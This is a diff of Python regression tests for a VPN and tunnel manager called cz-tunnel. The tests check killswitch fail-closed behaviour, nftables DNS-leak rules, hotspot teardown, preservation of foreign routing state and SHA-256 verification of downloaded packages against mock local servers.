+        (self.sys_net / "lan0").mkdir()
+        share_state = self.base / "p16-share-state"
+        share_state.write_text("MODE=lan\nIFACE=lan0\nADDR=10.42.0.1/24\n", encoding="utf-8")
+        extra = {"CZ_SHARE_STATE_FILE": str(share_state)}
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p16-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+            extra_env=extra,
+        )
+        self.assertEqual(
+            self.run_cli("up", "--scene", "travel-router", "--profile", "p16-wg", "--storage", "ephemeral", extra_env=extra).returncode,
+            0,
+        )
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "GW")
+
+        # 1. Watcher startup failure MUST fail closed and keep strict GW firewall active!
+        r_pg_fail = self.run_cli(
+            "portal-grace",
+            "--seconds",
+            "60",
+            extra_env={**extra, "CZ_TUNNEL_FAKE_FAIL_UNITS": "cz-tunnel-portal-grace.service"},
+        )
+        self.assertNotEqual(r_pg_fail.returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "GW")
+        nft_strict = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        self.assertIn("th dport { 53, 853 } drop", nft_strict)
+
+        # 2. Enter portal-grace -> flip USB Host->Slave (WAIT-LAN) -> grace expires -> flip Slave->Host => strict GW!
+        self.assertEqual(self.run_cli("portal-grace", "--seconds", "60", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "PORTAL")
+
+        shutil.rmtree(self.sys_net / "lan0")
+        (self.sys_net / "usb0").mkdir()
+        (self.sys_net / "usb0" / "carrier").write_text("1\n", encoding="utf-8")
+        self.assertEqual(self.run_cli("_usb-event", "remove", "lan0", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "WAIT-LAN")
+
+        # Advance past deadline while in WAIT-LAN and exercise _portal-grace-watch
+        st_path = self.run_dir / "state.json"
+        st_data = json.loads(st_path.read_text(encoding="utf-8"))
+        st_data["portal_grace_until"] = int(time.time()) - 2
+        st_path.write_text(json.dumps(st_data), encoding="utf-8")
+
+        self.assertEqual(
+            self.run_cli("_portal-grace-watch", extra_env={**extra, "CZ_TUNNEL_PORTAL_POLL_INTERVAL": "0.02"}).returncode,
+            0,
+        )
+        # Still waiting on lan0, but portal-grace is already locked out!
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "WAIT-LAN")
+
+        # Restore lan0 -> resumes directly to strict GW (NEVER back to unshielded PORTAL!)
+        shutil.rmtree(self.sys_net / "usb0")
+        (self.sys_net / "lan0").mkdir()
+        self.assertEqual(self.run_cli("_usb-event", "add", "lan0", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("status", "--badge", extra_env=extra).stdout.strip(), "GW")
+        st_resumed = json.loads(self.run_cli("status", "--json", extra_env=extra).stdout)
+        self.assertEqual(st_resumed["switches"]["dns"], "tunnel-strict")
+        self.assertIsNone(st_resumed["portal_grace_until"])
+        nft_resumed = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        self.assertIn("th dport { 53, 853 } drop", nft_resumed)
+        self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', nft_resumed)
+        self.run_cli("down", extra_env=extra)
+
+    def test_p1_7_forward_guard_drops_precede_conntrack_established_accept(self) -> None:
+        # 1. travel-router strict forward_guard
+        gw_nft = CZ_MOD.render_nftables_ruleset(
+            switches=CZ_MOD.SCENE_PRESETS["travel-router"],
+            status="up",
+            share_info={"mode": "hotspot", "iface": "wlan0", "addr": "10.42.0.1/24", "subnet": "10.42.0.0/24"},
+        )
+        gw_fwd = CZ_MOD.extract_nft_chain_rules(gw_nft, "forward_guard")
+        drop_idx = next(i for i, r in enumerate(gw_fwd) if 'oifname { "wlan*"' in r and "drop" in r)
+        ct_indices = [i for i, r in enumerate(gw_fwd) if "ct state established,related accept" in r]
+        self.assertTrue(ct_indices)
+        for cti in ct_indices:
+            self.assertLess(drop_idx, cti, f"Physical forward drop must precede ct established accept: {gw_fwd}")
+            self.assertIn('iifname { "wg0", "tun0", "tailscale0" }', gw_fwd[cti])
+
+        # 2. iot-tap strict RFC1918 quarantine forward_guard
+        tap_nft = CZ_MOD.render_nftables_ruleset(
+            switches=CZ_MOD.SCENE_PRESETS["iot-tap"],
+            status="up",
+        )
+        tap_fwd = CZ_MOD.extract_nft_chain_rules(tap_nft, "forward_guard")
+        rfc_drop_idx = next(i for i, r in enumerate(tap_fwd) if "192.168.0.0/16" in r and "drop" in r)
+        tap_ct = [i for i, r in enumerate(tap_fwd) if "ct state established,related accept" in r]
+        self.assertTrue(tap_ct)
+        for cti in tap_ct:
+            self.assertLess(rfc_drop_idx, cti, f"RFC1918 quarantine drop must precede ct established accept: {tap_fwd}")
+            self.assertIn('iifname "tun66"', tap_fwd[cti])
+
+    def test_p1_8_incompatible_switch_combinations_rejected_before_touching_state(self) -> None:
+        self.assertEqual(
+            self.run_cli("up", "--scene", "sidekick", "--upstream", "http://10.55.0.2:7890").returncode,
+            0,
+        )
+        invalid_combos = [
+            ("up", "--scene", "shield", "--scope", "env-only"),
+            ("up", "--scene", "surgical", "--killswitch", "strict", "--upstream", "socks5://127.0.0.1:1080"),
+            ("up", "--scene", "surgical", "--dns", "tunnel-strict", "--upstream", "socks5://127.0.0.1:1080"),
+            ("up", "--scene", "iot-tap", "--lan-bypass", "on", "--upstream", "socks5://192.168.1.50:1080"),
+            ("up", "--scene", "dropbox", "--engine", "redsocks", "--upstream", "http://192.168.1.50:8080"),
+        ]
+        for args in invalid_combos:
+            r = self.run_cli(*args)
+            self.assertNotEqual(r.returncode, 0, f"Should reject contradictory switch combo: {args}")
+            self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "HPRX")
+        self.run_cli("down")
+
+    def test_p1_9_verify_structural_dns_check_and_unexpected_worker_loss_sets_kill(self) -> None:
+        target = MockTargetHTTPServer(exit_ip="198.51.100.123")
+        try:
+            self.run_cli(
+                "import",
+                "--from",
+                "stdin",
+                "--name",
+                "p19-wg",
+                "--storage",
+                "ephemeral",
+                stdin_text=self._sample_wg_conf(),
+            )
+            self.assertEqual(
+                self.run_cli("up", "--scene", "shield", "--profile", "p19-wg", "--storage", "ephemeral").returncode,
+                0,
+            )
+
+            # 1. Tamper with nftables.conf: remove actual :53/:853 drop but leave a comment containing "53"
+            nft_p = self.run_dir / "nftables.conf"
+            orig_nft = nft_p.read_text(encoding="utf-8")
+            tampered_nft = orig_nft.replace(
+                "meta l4proto { tcp, udp } th dport { 53, 853 } drop",
+                "# fake comment mentioning port 53 only",
+            )
+            nft_p.write_text(tampered_nft, encoding="utf-8")
+            rv_leak = self.run_cli(
+                "verify",
+                "--json",
+                extra_env={"CZ_TUNNEL_VERIFY_URL": f"http://127.0.0.1:{target.port}/ip"},
+            )
+            self.assertNotEqual(rv_leak.returncode, 0)
+            vleak = json.loads(rv_leak.stdout)
+            self.assertFalse(vleak["ok"])
+            self.assertEqual(vleak["dns"], "LEAK")
+
+            # Restore valid nftables.conf -> verify passes
+            nft_p.write_text(orig_nft, encoding="utf-8")
+            rv_ok = self.run_cli(
+                "verify",
+                "--json",
+                extra_env={"CZ_TUNNEL_VERIFY_URL": f"http://127.0.0.1:{target.port}/ip"},
+            )
+            self.assertEqual(rv_ok.returncode, 0, rv_ok.stdout)
+            self.assertEqual(json.loads(rv_ok.stdout)["dns"], "OK")
+
+            # 2. Simulate unexpected wg0 interface loss -> status & verify BOTH transition to KILL!
+            dead_env = {"CZ_TUNNEL_FAKE_MISSING_IFACES": "wg0"}
+            self.assertEqual(self.run_cli("status", "--badge", extra_env=dead_env).stdout.strip(), "KILL")
+            # Persisted to state.json so inotify HUDs and subsequent status/verify calls agree
+            self.assertEqual(self.run_cli("status", "--badge").stdout.strip(), "KILL")
+            rv_kill = json.loads(self.run_cli("verify", "--json").stdout)
+            self.assertEqual(rv_kill["status"], "killswitch-hold")
+            self.assertEqual(rv_kill["badge"], "KILL")
+            self.assertFalse(rv_kill["worker_healthy"])
+            self.assertEqual(rv_kill["dns"], "BLOCKED")
+            self.run_cli("down")
+        finally:
+            target.close()
+
+    def test_p1_10_ownership_preserves_foreign_wg0_routing_rules_and_ip_forward(self) -> None:
+        ip_fwd_file = self.base / "proc_ip_forward"
+        ip_fwd_file.write_text("0\n", encoding="utf-8")
+        extra = {"CZ_TUNNEL_PROC_IP_FORWARD": str(ip_fwd_file)}
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "p110-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+            extra_env=extra,
+        )
+
+        # 1. Pre-existing foreign wg0 must NOT be deleted or overwritten!
+        (self.sys_net / "wg0").mkdir()
+        r_foreign_wg = self.run_cli("up", "--scene", "shield", "--profile", "p110-wg", "--storage", "ephemeral", extra_env=extra)
+        self.assertNotEqual(r_foreign_wg.returncode, 0)
+        self.assertIn("not managed by cz-tunnel", r_foreign_wg.stderr)
+        ops_wg = [" ".join(a) for a in self._read_net_ops()]
+        self.assertFalse(any("link del dev wg0" in c for c in ops_wg), ops_wg)
+        shutil.rmtree(self.sys_net / "wg0")
+
+        # 2. Pre-existing foreign ip rule priority 155 must NOT be overwritten!
+        r_foreign_rule = self.run_cli(
+            "up",
+            "--scene",
+            "shield",
+            "--profile",
+            "p110-wg",
+            "--storage",
+            "ephemeral",
+            extra_env={**extra, "CZ_TUNNEL_FOREIGN_RULE_PRIOS": "155"},
+        )
+        self.assertNotEqual(r_foreign_rule.returncode, 0)
+        self.assertIn("155", r_foreign_rule.stderr)
+
+        # 3. Sidekick (env-only) and Surgical teardowns must emit ZERO ip rule del / ip route flush commands!
+        (self.run_dir / ".net_ops.jsonl").unlink(missing_ok=True)
+        self.assertEqual(self.run_cli("up", "--scene", "sidekick", "--upstream", "http://10.55.0.2:7890", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("up", "--scene", "surgical", "--upstream", "socks5://127.0.0.1:1080", extra_env=extra).returncode, 0)
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        ops_non_tun = [" ".join(a) for a in self._read_net_ops()]
+        self.assertFalse(any("rule del" in c or "route flush" in c or "link del dev wg0" in c for c in ops_non_tun), ops_non_tun)
+
+        # 4. Dropbox enables ip_forward (0 -> 1) and teardown restores original ip_forward=0!
+        (self.sys_net / "lan0").mkdir()
+        self.assertEqual(
+            self.run_cli("up", "--scene", "dropbox", "--upstream", "ssh://op@198.51.100.44:22", extra_env=extra).returncode,
+            0,
+        )
+        self.assertEqual(ip_fwd_file.read_text(encoding="utf-8").strip(), "1")
+        self.assertEqual(self.run_cli("down", extra_env=extra).returncode, 0)
+        self.assertEqual(ip_fwd_file.read_text(encoding="utf-8").strip(), "0")
+
+    def test_p2_15_cz_pkg_singbox_github_fallback_enforces_mandatory_sha256(self) -> None:
+        import hashlib
+
+        cz_pkg_txt = (REPO_ROOT / "scripts" / "cz-pkg").read_text(encoding="utf-8")
+        m_py = CZ_MOD.re.search(
+            r'python3 - "\$arch" "\$tmp_dir/sing-box\.deb" "\$\{CZ_PKG_SINGBOX_API_URL:-\}" <<\'PY\'\n(.*?)\nPY',
+            cz_pkg_txt,
+            CZ_MOD.re.S,
+        )
+        self.assertIsNotNone(m_py, "Could not extract sing-box SHA256 verifier from scripts/cz-pkg")
+        verifier_code = m_py.group(1)
+
+        deb_bytes = b"!<arch>\ndebian-binary   mock-sing-box-arm64-deb\n"
+        good_sha = hashlib.sha256(deb_bytes).hexdigest()
+        mode_holder = {"digest": None, "checksum_file": False}
+
+        class ReleaseHandler(http.server.BaseHTTPRequestHandler):
+            def do_GET(self):  # noqa: N802
+                host_port = f"127.0.0.1:{self.server.server_address[1]}"
+                if self.path == "/latest":
+                    assets = [
+                        {
+                            "name": "sing-box_1.12.0_linux_arm64.deb",
+                            "browser_download_url": f"http://{host_port}/sing-box.deb",
+                            "digest": mode_holder["digest"],
+                        }
+                    ]
+                    if mode_holder["checksum_file"]:
+                        assets.append(
+                            {
+                                "name": "checksums.txt",
+                                "browser_download_url": f"http://{host_port}/checksums.txt",
+                            }
+                        )
+                    body = json.dumps({"assets": assets}).encode("utf-8")
+                elif self.path == "/checksums.txt":
+                    body = f"{good_sha}  sing-box_1.12.0_linux_arm64.deb\n".encode("utf-8")
+                else:
+                    body = deb_bytes
+                self.send_response(200)
+                self.send_header("Content-Length", str(len(body)))
+                self.end_headers()
+                self.wfile.write(body)
+
+            def log_message(self, fmt, *args):
+                pass
+
+        with _ThreadedTCPServer(("127.0.0.1", 0), ReleaseHandler) as srv:
+            port = srv.server_address[1]
+            threading.Thread(target=srv.serve_forever, daemon=True).start()
+            try:
+                out_deb = self.base / "dl-sing-box.deb"
+                api_url = f"http://127.0.0.1:{port}/latest"
+
+                # 1. Missing digest and no checksum file -> MUST fail closed (exit 2)!
+                r_no_sha = subprocess.run(
+                    ["python3", "-c", verifier_code, "arm64", str(out_deb), api_url],
+                    capture_output=True,
+                    text=True,
+                    check=False,
+                )
+                self.assertEqual(r_no_sha.returncode, 2)
+                self.assertFalse(out_deb.exists())
+
+                # 2. Mismatched SHA-256 -> MUST fail closed (exit 2)!
+                mode_holder["digest"] = "sha256:" + ("0" * 64)
+                r_bad_sha = subprocess.run(
+                    ["python3", "-c", verifier_code, "arm64", str(out_deb), api_url],
+                    capture_output=True,
+                    text=True,
+                    check=False,
+                )
+                self.assertEqual(r_bad_sha.returncode, 2)
+                self.assertFalse(out_deb.exists())
+
+                # 3. Missing GitHub asset.digest field but valid release checksums.txt -> succeeds!
+                mode_holder["digest"] = None
+                mode_holder["checksum_file"] = True
+                r_cs_ok = subprocess.run(
+                    ["python3", "-c", verifier_code, "arm64", str(out_deb), api_url],
+                    capture_output=True,
+                    text=True,
+                    check=False,
+                )
+                self.assertEqual(r_cs_ok.returncode, 0, r_cs_ok.stderr)
+                self.assertEqual(out_deb.read_bytes(), deb_bytes)
+                out_deb.unlink()
+
+                # 4. Valid asset.digest sha256:... -> succeeds!
+                mode_holder["digest"] = f"sha256:{good_sha}"
+                mode_holder["checksum_file"] = False
+                r_ok = subprocess.run(
+                    ["python3", "-c", verifier_code, "arm64", str(out_deb), api_url],
+                    capture_output=True,
+                    text=True,
+                    check=False,
+                )
+                self.assertEqual(r_ok.returncode, 0, r_ok.stderr)
+                self.assertEqual(out_deb.read_bytes(), deb_bytes)
+            finally:
+                srv.shutdown()
+
+    # ── Round 2 PR Review Regression Coverage (P0 #1-#3, P1 #4-#7, P2 #8-#9) ──
+
+    def _setup_mock_cz_share_env(self) -> tuple[Path, Path, Path, dict[str, str]]:
+        share_run = self.base / "r2-run-cz-share"
+        share_conf = self.base / "r2-cz-share.conf"
+        (self.sys_net / "wlan0").mkdir(exist_ok=True)
+        nm_state_dir = self.base / "r2-mock-nm"
+        nm_state_dir.mkdir(exist_ok=True)
+        wifi_radio_file = nm_state_dir / "wifi_radio"
+        wifi_radio_file.write_text("enabled\n", encoding="utf-8")
+        con_up_file = nm_state_dir / "con_active"
+
+        fake_bin = self.base / "r2-fake-share-bin"
+        fake_bin.mkdir(exist_ok=True)
+        mock_nmcli = fake_bin / "nmcli"
+        mock_nmcli.write_text(
+            "#!/bin/sh\n"
+            f'RADIO_FILE="{wifi_radio_file}"\n'
+            f'CON_FILE="{con_up_file}"\n'
+            'case "$*" in\n'
+            '  "radio wifi") cat "$RADIO_FILE"; exit 0 ;;\n'
+            '  *"connection add"*) exit 0 ;;\n'
+            '  *"connection up cz-share"*) touch "$CON_FILE"; exit 0 ;;\n'
+            '  *"connection delete cz-share"*) rm -f "$CON_FILE"; exit 0 ;;\n'
+            '  *"connection show cz-share"*)\n'
+            '    if [ -f "$CON_FILE" ]; then echo "activated"; exit 0; else exit 1; fi ;;\n'
+            '  *) exit 0 ;;\n'
+            'esac\n',
+            encoding="utf-8",
+        )
+        mock_nmcli.chmod(0o755)
+        for stub in ("iw", "logger"):
+            sp = fake_bin / stub
+            sp.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8")
+            sp.chmod(0o755)
+
+        cz_tunnel_wrap = fake_bin / "cz-tunnel-wrap"
+        cz_tunnel_wrap.write_text(
+            f'#!/bin/sh\nexec python3 "{CZ_TUNNEL_BIN}" "$@"\n',
+            encoding="utf-8",
+        )
+        cz_tunnel_wrap.chmod(0o755)
+
+        cz_share_script = REPO_ROOT / "scripts" / "cz-share"
+        share_env = self.env(
+            {
+                "PATH": f"{fake_bin}:{os.environ.get('PATH', '')}",
+                "CZ_SHARE_SANDBOX": "1",
+                "CZ_SHARE_RUN_DIR": str(share_run),
+                "CZ_SHARE_CONF_FILE": str(share_conf),
+                "CZ_SHARE_STATE_FILE": str(share_run / "state"),
+                "CZ_SHARE_SYS_NET": str(self.sys_net),
+                "CZ_SHARE_BIN": str(cz_share_script),
+                "CZ_TUNNEL_BIN": str(cz_tunnel_wrap),
+                "CZ_TUNNEL_STATE_FILE": str(self.run_dir / "state.json"),
+            }
+        )
+        return cz_share_script, share_run, con_up_file, share_env
+
+    def test_r2_p0_1_travel_router_teardown_and_transitions_no_deadlock(self) -> None:
+        cz_share_script, share_run, con_up_file, share_env = self._setup_mock_cz_share_env()
+
+        def run_tunnel_bounded(*args: str, stdin_text: str | None = None) -> subprocess.CompletedProcess[str]:
+            return subprocess.run(
+                ["python3", str(CZ_TUNNEL_BIN), *args],
+                env=share_env,
+                input=stdin_text,
+                capture_output=True,
+                text=True,
+                timeout=4.0,
+                check=False,
+            )
+
+        def run_share_bounded(*args: str) -> subprocess.CompletedProcess[str]:
+            return subprocess.run(
+                ["bash", str(cz_share_script), *args],
+                env=share_env,
+                capture_output=True,
+                text=True,
+                timeout=4.0,
+                check=False,
+            )
+
+        r_imp = run_tunnel_bounded(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "r2-tr-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+        )
+        self.assertEqual(r_imp.returncode, 0, r_imp.stderr)
+
+        # ── Entry Point A: `cz-tunnel up --scene travel-router` (auto_started_share=True) ──
+        # A1. Startup -> ordinary `cz-tunnel down`
+        r_up = run_tunnel_bounded("up", "--scene", "travel-router", "--profile", "r2-tr-wg")
+        self.assertEqual(r_up.returncode, 0, r_up.stderr)
+        self.assertTrue(con_up_file.exists())
+        self.assertIn("MODE=hotspot", (share_run / "state").read_text(encoding="utf-8"))
+        self.assertIn("UPLINK=r2-tr-wg", (share_run / "state").read_text(encoding="utf-8"))
+        st_up = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertEqual(st_up["status"], "up")
+        self.assertEqual(st_up["badge"], "GW")
+        self.assertIn('oifname "wlan0" ip daddr 10.42.0.0/24 accept', (self.run_dir / "nftables.conf").read_text())
+
+        r_down = run_tunnel_bounded("down")
+        self.assertEqual(r_down.returncode, 0, r_down.stderr)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        st_off = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertFalse(st_off["active"])
+        self.assertEqual(st_off["status"], "off")
+        self.assertFalse((self.run_dir / "nftables.conf").exists())
+
+        # A2. Startup -> `cz-tunnel down --keep-killswitch` (exact deadlock reproduction from Round 2!)
+        self.assertEqual(run_tunnel_bounded("up", "--scene", "travel-router", "--profile", "r2-tr-wg").returncode, 0)
+        self.assertTrue(con_up_file.exists())
+        r_hold = run_tunnel_bounded("down", "--keep-killswitch")
+        self.assertEqual(r_hold.returncode, 0, r_hold.stderr)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        st_hold = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertFalse(st_hold["active"])
+        self.assertEqual(st_hold["status"], "killswitch-hold")
+        self.assertEqual(st_hold["badge"], "KILL")
+        nft_hold = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        self.assertIn('oifname { "lo", "usb0" } accept', nft_hold)
+        self.assertIn("dport { 53, 853 } drop", nft_hold)
+        self.assertNotIn('oifname "wlan0" ip daddr 10.42.0.0/24 accept', nft_hold)
+        self.assertEqual(run_tunnel_bounded("down").returncode, 0)
+
+        # A3. Startup -> scene replacement (`travel-router` -> `shield`)
+        self.assertEqual(run_tunnel_bounded("up", "--scene", "travel-router", "--profile", "r2-tr-wg").returncode, 0)
+        self.assertTrue(con_up_file.exists())
+        r_rep = run_tunnel_bounded("up", "--scene", "shield", "--profile", "r2-tr-wg")
+        self.assertEqual(r_rep.returncode, 0, r_rep.stderr)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        st_rep = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertTrue(st_rep["active"])
+        self.assertEqual(st_rep["scene"], "shield")
+        self.assertEqual(st_rep["badge"], "WG")
+        self.assertNotIn('oifname "wlan0" ip daddr 10.42.0.0/24 accept', (self.run_dir / "nftables.conf").read_text())
+        self.assertEqual(run_tunnel_bounded("down").returncode, 0)
+
+        # ── Entry Point B: `cz-share set-uplink r2-tr-wg && cz-share hotspot` ──
+        self.assertEqual(run_share_bounded("set-uplink", "r2-tr-wg").returncode, 0)
+        # B1. Shutdown via `cz-share off`
+        self.assertEqual(run_share_bounded("hotspot").returncode, 0)
+        self.assertTrue(con_up_file.exists())
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["badge"], "GW")
+        self.assertEqual(run_share_bounded("off").returncode, 0)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["status"], "off")
+        self.assertFalse((self.run_dir / "nftables.conf").exists())
+
+        # B2. Shutdown via `cz-tunnel down` (must also stop downstream hotspot so sharing never leaks unencrypted!)
+        self.assertEqual(run_share_bounded("hotspot").returncode, 0)
+        self.assertTrue(con_up_file.exists())
+        self.assertEqual(run_tunnel_bounded("down").returncode, 0)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["status"], "off")
+        self.assertFalse((self.run_dir / "nftables.conf").exists())
+
+        # B3. Shutdown via `cz-tunnel down --keep-killswitch` + scene replacement
+        self.assertEqual(run_share_bounded("hotspot").returncode, 0)
+        self.assertEqual(run_tunnel_bounded("down", "--keep-killswitch").returncode, 0)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["badge"], "KILL")
+        self.assertEqual(run_share_bounded("off").returncode, 0)
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["status"], "off")
+
+        self.assertEqual(run_share_bounded("hotspot").returncode, 0)
+        self.assertEqual(run_tunnel_bounded("up", "--scene", "shield", "--profile", "r2-tr-wg").returncode, 0)
+        self.assertFalse(con_up_file.exists())
+        self.assertIn("MODE=off", (share_run / "state").read_text(encoding="utf-8"))
+        self.assertEqual(json.loads((self.run_dir / "state.json").read_text())["scene"], "shield")
+        self.assertEqual(run_tunnel_bounded("down").returncode, 0)
+
+    def test_r2_p0_2_portal_grace_cold_start_stale_state_skipped_unit_and_auto_expiry(self) -> None:
+        unit_text = (REPO_ROOT / "overlays" / "systemd" / "cz-tunnel-portal-grace.service").read_text(encoding="utf-8")
+        self.assertNotIn("ConditionPathExists", unit_text)
+
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "r2-pg-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+        )
+        # Ensure cold-start condition: zero pre-existing state.json!
+        state_file = self.run_dir / "state.json"
+        state_file.unlink(missing_ok=True)
+        self.assertFalse(state_file.exists())
+
+        watch_env = {
+            "CZ_TUNNEL_FAKE_SPAWN_WATCHER": "1",
+            "CZ_TUNNEL_PORTAL_POLL_INTERVAL": "0.2",
+            "CZ_TUNNEL_PORTAL_MIN_WAIT": "999",
+        }
+        try:
+            # 1. Skipped systemd unit on cold start MUST fail closed and leave zero state.json / permissive nftables
+            r_skip = self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "r2-pg-wg",
+                "--dns",
+                "portal-grace=30",
+                "--storage",
+                "ephemeral",
+                extra_env={**watch_env, "CZ_TUNNEL_FAKE_SKIP_UNITS": "cz-tunnel-portal-grace.service"},
+            )
+            self.assertNotEqual(r_skip.returncode, 0)
+            self.assertFalse(state_file.exists())
+            self.assertFalse((self.run_dir / "nftables.conf").exists())
+
+            # 2. Cold start with no state.json -> watcher starts AFTER state.json is published and auto-expires
+            #    without ANY manual status, verify, or _portal-grace-watch invocation!
+            r_cold = self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "r2-pg-wg",
+                "--dns",
+                "portal-grace=5",
+                "--storage",
+                "ephemeral",
+                extra_env=watch_env,
+            )
+            self.assertEqual(r_cold.returncode, 0, r_cold.stderr)
+            st_init = json.loads(state_file.read_text(encoding="utf-8"))
+            self.assertEqual(st_init["status"], "portal-grace")
+            self.assertEqual(st_init["badge"], "PORTAL")
+            self.assertIsInstance(st_init["portal_grace_until"], int)
+            pid_file = self.run_dir / ".fake-portal-watcher.pid"
+            self.assertTrue(pid_file.is_file(), "Background portal watcher PID was not spawned")
+
+            deadline = time.monotonic() + 7.5
+            expired_state = st_init
+            while time.monotonic() < deadline:
+                expired_state = json.loads(state_file.read_text(encoding="utf-8"))
+                if expired_state.get("status") == "up":
+                    break
+                time.sleep(0.25)
+            self.assertEqual(expired_state["status"], "up", f"Cold-start portal-grace did not auto-expire: {expired_state}")
+            self.assertEqual(expired_state["badge"], "WG")
+            self.assertIsNone(expired_state["portal_grace_until"])
+            self.assertEqual(expired_state["switches"]["dns"], "tunnel-strict")
+            nft_after_cold = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+            self.assertIn("dport { 53, 853 } drop", nft_after_cold)
+            self.assertIn('oifname { "wlan*", "wlx*", "lan*", "eth*", "en*", "ppp*", "wwan*" } drop', nft_after_cold)
+
+            # 3. Replacement starting from stale `killswitch-hold` state.json -> watcher sees new deadline & auto-expires
+            self.assertEqual(self.run_cli("down", "--keep-killswitch", extra_env=watch_env).returncode, 0)
+            self.assertEqual(json.loads(state_file.read_text(encoding="utf-8"))["status"], "killswitch-hold")
+
+            r_rep = self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "r2-pg-wg",
+                "--dns",
+                "portal-grace=5",
+                "--storage",
+                "ephemeral",
+                extra_env=watch_env,
+            )
+            self.assertEqual(r_rep.returncode, 0, r_rep.stderr)
+            self.assertEqual(json.loads(state_file.read_text(encoding="utf-8"))["badge"], "PORTAL")
+
+            deadline2 = time.monotonic() + 7.5
+            rep_state = {}
+            while time.monotonic() < deadline2:
+                rep_state = json.loads(state_file.read_text(encoding="utf-8"))
+                if rep_state.get("status") == "up":
+                    break
+                time.sleep(0.25)
+            self.assertEqual(rep_state.get("status"), "up", f"Replacement portal-grace did not auto-expire: {rep_state}")
+            self.assertEqual(rep_state.get("badge"), "WG")
+
+            # 4. Skipped watcher on `cz-tunnel portal-grace` immediately restores strict protection
+            r_pg_skip = self.run_cli(
+                "portal-grace",
+                "--seconds",
+                "60",
+                extra_env={**watch_env, "CZ_TUNNEL_FAKE_SKIP_UNITS": "cz-tunnel-portal-grace.service"},
+            )
+            self.assertNotEqual(r_pg_skip.returncode, 0)
+            st_restored = json.loads(state_file.read_text(encoding="utf-8"))
+            self.assertEqual(st_restored["status"], "up")
+            self.assertEqual(st_restored["badge"], "WG")
+            self.assertIn("dport { 53, 853 } drop", (self.run_dir / "nftables.conf").read_text(encoding="utf-8"))
+        finally:
+            self.run_cli("down", extra_env=watch_env)
+
+    def test_r2_p0_3_portal_expiration_fails_closed_on_routing_conflict_or_dns_failure(self) -> None:
+        self.run_cli(
+            "import",
+            "--from",
+            "stdin",
+            "--name",
+            "r2-p03-wg",
+            "--storage",
+            "ephemeral",
+            stdin_text=self._sample_wg_conf(),
+        )
+
+        # ── Case A: Persistent routing rule priority 155 conflict at expiration ──
+        self.assertEqual(
+            self.run_cli(
+                "up",
+                "--scene",
+                "shield",
+                "--profile",
+                "r2-p03-wg",
+                "--dns",
+                "portal-grace=120",
+                "--storage",
+                "ephemeral",
+            ).returncode,
+            0,
+        )
+        # Force deadline past due
+        st_p = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        st_p["portal_grace_until"] = int(time.time()) - 1
+        (self.run_dir / "state.json").write_text(json.dumps(st_p), encoding="utf-8")
+
+        conflict_env = {"CZ_TUNNEL_FOREIGN_RULE_PRIOS": "155"}
+        r_watch = self.run_cli("_portal-grace-watch", extra_env=conflict_env)
+        self.assertEqual(r_watch.returncode, 0, r_watch.stderr)
+
+        st_after = json.loads((self.run_dir / "state.json").read_text(encoding="utf-8"))
+        self.assertFalse(st_after["active"])
+        self.assertEqual(st_after["status"], "killswitch-hold")
+        self.assertEqual(st_after["badge"], "KILL")
+        self.assertIsNone(st_after["portal_grace_until"])
+        nft_txt = (self.run_dir / "nftables.conf").read_text(encoding="utf-8")
+        self.assertIn('oifname { "lo", "usb0" } accept', nft_txt)
